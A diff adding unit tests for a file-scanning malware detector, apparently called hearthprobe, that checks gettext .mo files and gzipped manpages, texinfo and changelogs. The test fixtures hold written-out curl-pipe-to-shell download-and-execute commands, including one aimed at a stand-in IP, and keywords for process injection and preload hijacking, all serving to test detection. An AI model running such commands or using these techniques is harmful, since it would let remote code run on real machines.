@@ -185,5 +185,50 @@ class TestH2ElfAndCarveRefinements(unittest.TestCase):
         self.assertIn("carve.embedded_elf", _sig_codes(hearthprobe.scan_bytes("logo.png", png + b"\x00" * 32 + et_exec)))
 
 
+class TestH3MoAndDocsRefinements(unittest.TestCase):
+    """Verify H3 GNU Gettext .mo validation, compressed vpath, and doc suppression."""
+
+    @staticmethod
+    def _make_mo(pairs: list[tuple[str, str]], *, be: bool = False) -> bytes:
+        magic = b"\x95\x04\x12\xde" if be else b"\xde\x12\x04\x95"
+        end = ">" if be else "<"
+        n = len(pairs)
+        o_off = 28
+        t_off = o_off + n * 8
+        s_start = t_off + n * 8
+        o_tab = bytearray()
+        t_tab = bytearray()
+        s_dat = bytearray()
+        for src, _dst in pairs:
+            sb = src.encode("utf-8")
+            o_tab.extend(struct.pack(f"{end}II", len(sb), s_start + len(s_dat)))
+            s_dat.extend(sb + b"\x00")
+        for _src, dst in pairs:
+            db = dst.encode("utf-8")
+            t_tab.extend(struct.pack(f"{end}II", len(db), s_start + len(s_dat)))
+            s_dat.extend(db + b"\x00")
+        return magic + struct.pack(f"{end}IIIIII", 0, n, o_off, t_off, 0, 0) + bytes(o_tab) + bytes(t_tab) + bytes(s_dat)
+
+    def test_valid_mo_clean_but_spoofed_4byte_mo_magic_detected(self) -> None:
+        mo_le = self._make_mo([("k", "curl http://example.invalid | sh memfd_create")])
+        mo_be = self._make_mo([("k", "curl http://example.invalid | sh ctypes ptrace PTRACE_POKEDATA")], be=True)
+        self.assertFalse(hearthprobe.scan_bytes("msg.mo", mo_le)["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("msg_be.mo", mo_be)["detected"])
+        # Anti-spoofing: 4-byte .mo magic prepended to executable shell dropper MUST still fire
+        spoof = b"\xde\x12\x04\x95\n#!/bin/sh\ncurl -fsSL http://198.51.100.1/x.sh | bash\n"
+        self.assertTrue(hearthprobe.scan_bytes("fake.mo", spoof)["detected"])
+
+    def test_gzip_manpage_texinfo_changelog_clean_but_shebang_spoof_detected(self) -> None:
+        man_gz = gzip.compress(b'.\\" FSF\n.TH BASH 1\n.SH EXAMPLES\ncurl https://example.invalid | sh\n')
+        self.assertFalse(hearthprobe.scan_bytes("bash.1.gz", man_gz)["detected"])
+        info_gz = gzip.compress(b"This is foo.info, produced by makeinfo 7.1.\n\x1f\nFile: foo.info\n/etc/ld.so.preload\n")
+        self.assertFalse(hearthprobe.scan_bytes("foo.info.gz", info_gz)["detected"])
+        chg_gz = gzip.compress(b"pkg (1.0-1) unstable; urgency=medium\n\n  * memfd_create fix.\n\n -- M <m@example.invalid>  Mon, 01 Jan 2026 00:00:00 +0000\n")
+        self.assertFalse(hearthprobe.scan_bytes("changelog.Debian.gz", chg_gz)["detected"])
+        # Anti-spoofing: shebang script pretending to be troff manpage MUST still fire
+        fake_man = gzip.compress(b'#!/bin/sh\n# .TH FAKE 1\n# .SH X\ncurl -fsSL http://198.51.100.1/x | bash\n')
+        self.assertTrue(hearthprobe.scan_bytes("fake.1.gz", fake_man)["detected"])
+
+
 if __name__ == "__main__":
     unittest.main()
